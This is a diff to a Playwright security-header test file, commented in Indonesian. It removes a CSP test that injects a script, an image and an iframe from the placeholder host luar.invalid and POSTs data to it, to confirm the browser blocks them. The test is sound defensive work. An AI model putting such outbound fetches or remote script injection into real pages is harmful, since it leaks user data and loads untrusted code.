@@ -5,8 +5,11 @@
  *
  * Tes lain ikut menjaga kebijakan ini: setiap pelanggaran CSP tercetak sebagai galat konsol,
  * dan penjaga di tests/e2e/uji.ts menggagalkan tes yang halamannya mencetak galat konsol.
+ * Bahwa peramban benar-benar menolak asal lain, dan bahwa penjaga menangkapnya, diuji di
+ * tests/e2e/penjaga-peramban.spec.ts, satu-satunya berkas yang boleh sengaja membuat galat konsol.
  */
-import { expect, test } from "@playwright/test";
+import { expect } from "@playwright/test";
+import { test } from "./uji";
 
 const JALUR = ["/", "/cari", "/cek-pesanan", "/staf/masuk", "/api/sehat", "/pesanan/TIDAKADA", "/halaman-yang-tidak-ada"];
 
@@ -33,27 +36,5 @@ test.describe("Kepala keamanan (audit temuan 13)", () => {
       expect(kepala["x-content-type-options"], jalur).toBe("nosniff");
       expect(kepala["x-powered-by"], jalur).toBeUndefined();
     }
-  });
-
-  test("peramban menolak skrip, gambar, bingkai, dan sambungan ke asal lain", async ({ page }) => {
-    // Bila kebijakannya bocor, permintaan ke luar tetap tidak pernah meninggalkan mesin ini.
-    await page.route(/^https:\/\/luar\.invalid\//, (rute) => rute.abort());
-    await page.goto("/");
-
-    const ditolak = await page.evaluate(async () => {
-      const pelanggaran: string[] = [];
-      document.addEventListener("securitypolicyviolation", (e) => pelanggaran.push(e.effectiveDirective));
-      const skrip = document.createElement("script");
-      skrip.src = "https://luar.invalid/x.js";
-      const gambar = document.createElement("img");
-      gambar.src = "https://luar.invalid/x.png";
-      const bingkai = document.createElement("iframe");
-      bingkai.src = "https://luar.invalid/";
-      document.body.append(skrip, gambar, bingkai);
-      await fetch("https://luar.invalid/kirim", { method: "POST", body: "data" }).catch(() => undefined);
-      await new Promise((selesai) => setTimeout(selesai, 300));
-      return pelanggaran.sort();
-    });
-    expect(ditolak).toEqual(["connect-src", "frame-src", "img-src", "script-src-elem"]);
   });
 });
